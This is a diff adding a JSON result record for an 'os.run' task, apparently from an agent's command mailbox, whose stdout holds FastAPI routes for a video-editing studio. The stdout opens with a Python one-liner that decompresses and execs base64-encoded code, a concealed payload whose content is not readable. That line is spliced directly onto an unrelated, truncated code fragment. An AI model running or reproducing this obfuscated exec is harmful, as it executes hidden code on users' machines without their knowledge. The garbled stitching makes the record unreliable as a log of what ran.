@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-jinus-transcribe-route-005",
+  "replyTo": "task-20261202-jinus-transcribe-route-005",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T13:59:42.102245+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNody7EKwjAQANA9XyFdkqDNpQ4ihU5+hjjE5ipX6CVckoJ/L3V/j7acpJ4E1RaIp5SRjX6MkCWtONcCK3Er/T64wXkoKDsKHNTlr74gzykSfybd6nLX1gmGaKyi6U8W4mh0ByETlNoiJcBINQlUCVxmoTd22qosxNUc5Un91fuRzsPN+5dVPyPJNRU=')).decode())\no.list_media_assets()}\n\n@app.get(\"/api/studio/editor/recipes\")\nasync def list_studio_editor_recipes():\n    from video_recipes import RECIPES_CATALOG\n    return {\"recipes\": RECIPES_CATALOG}\n\n@app.post(\"/api/studio/editor/transcribe\")\nasync def transcribe_studio_video(req: Dict[str, Any]):\n    from video_recipes import transcribe_words\n    video_path = req.get(\"video_path\") or \"\"\n    language = req.get(\"language\") or \"tr\"\n    if not video_path:\n        raise HTTPException(status_code=400, detail=\"مسیر ویدیو مشخص نشده است.\")\n    return await transcribe_words(video_path, language=language)\n\n@app.post(\"/api/studio/editor/run\")\nasync def run_studio_editor_recipe(req: Dict[str, Any]):\n    from video_recipes import run_recipe\n    recipe_id = (req.get(\"recipe_id\") or \"\").strip()\n    if not recipe_id:\n        raise HTTPException(status_code=400, detail=\"شناسه پریست (recipe_id) الزامی است.\")\n    try:\n        return await run_recipe(\n            recipe_id=recipe_id,\n            video_path=req.get(\"video_path\"),\n            instagram_url=req.get(\"instagram_url\"),\n            words=req.get(\"words\"),\n            voiceover_text=req.get(\"voiceover_text\"),\n            voice=req.get(\"voice\") or \"tr-TR-EmelNeural\",\n            language=req.get(\"language\") or \"tr\",\n            font_size=int(req.get(\"font_size\") or 78),\n            margin_v=int(req.get(\"margin_v\") or 390),\n            start_sec=req.get(\"start_sec\"),\n            end_sec=req.get(\"end_sec\"),\n            fit_mode=req.get(\"fit_mode\") or \"crop\",\n            cover_sec=float(req.get(\"cover_sec\") or 1.0),\n            output_name=req.get(\"output_name\"),\n        )\n    except Exception as e:\n        return {\"success\": False, \"error\": str(e)}\n\n@app.post(\"/api/studio/editor/pack-queue\")\nasync def pack_studio_editor_to_queue(req: Dict[str,\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-172942.log",
+    "duration_ms": 1566,
+    "success": true
+  }
+}
